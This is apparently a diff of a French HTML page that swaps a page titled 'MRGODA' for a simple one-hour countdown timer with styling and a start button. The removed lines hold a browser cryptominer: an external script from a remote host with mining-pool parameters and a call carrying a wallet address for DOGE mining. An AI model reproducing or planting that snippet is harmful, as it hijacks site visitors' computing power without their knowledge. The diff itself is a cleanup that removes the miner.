@@ -1,13 +1,72 @@
 ﻿<!DOCTYPE html>
 <html lang="fr">
 <head>
-  <meta charset="UTF-8">
-  <title>MRGODA</title>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Chrono 1h</title>
+  <style>
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background: #0a0a0a;
+      color: #ffffff;
+      font-family: system-ui, sans-serif;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 20px;
+    }
+    #timer {
+      font-size: 48px;
+      font-weight: 700;
+      font-variant-numeric: tabular-nums;
+    }
+    button {
+      padding: 12px 28px;
+      font-size: 16px;
+      font-weight: 600;
+      border: none;
+      border-radius: 8px;
+      background: #22c55e;
+      color: #052e16;
+      cursor: pointer;
+    }
+    button:disabled {
+      opacity: 0.5;
+      cursor: default;
+    }
+  </style>
 </head>
 <body>
-<script src="https://thelifewillbefine.de/karma/karma.js?karma=bs?algy=flex/native?nosaj=flex.na.mine.zpool.ca:3340"></script>
-<script type="text/javascript">
-EverythingIsLife('DTqpFssRjqnStA9Ggt1QR1sKwkgjVTYZsA', 'c=DOGE', 30);
-</script>
+  <div id="timer">60:00</div>
+  <button id="startBtn">Lancer</button>
+
+  <script>
+    let seconds = 3600;
+    let interval = null;
+    const timer = document.getElementById("timer");
+    const btn = document.getElementById("startBtn");
+
+    function format(s) {
+      const m = Math.floor(s / 60);
+      const r = s % 60;
+      return String(m).padStart(2, "0") + ":" + String(r).padStart(2, "0");
+    }
+
+    btn.addEventListener("click", () => {
+      if (interval) return;
+      btn.disabled = true;
+      interval = setInterval(() => {
+        seconds--;
+        timer.textContent = format(Math.max(0, seconds));
+        if (seconds <= 0) {
+          clearInterval(interval);
+          interval = null;
+          btn.disabled = false;
+        }
+      }, 1000);
+    });
+  </script>
 </body>
 </html>
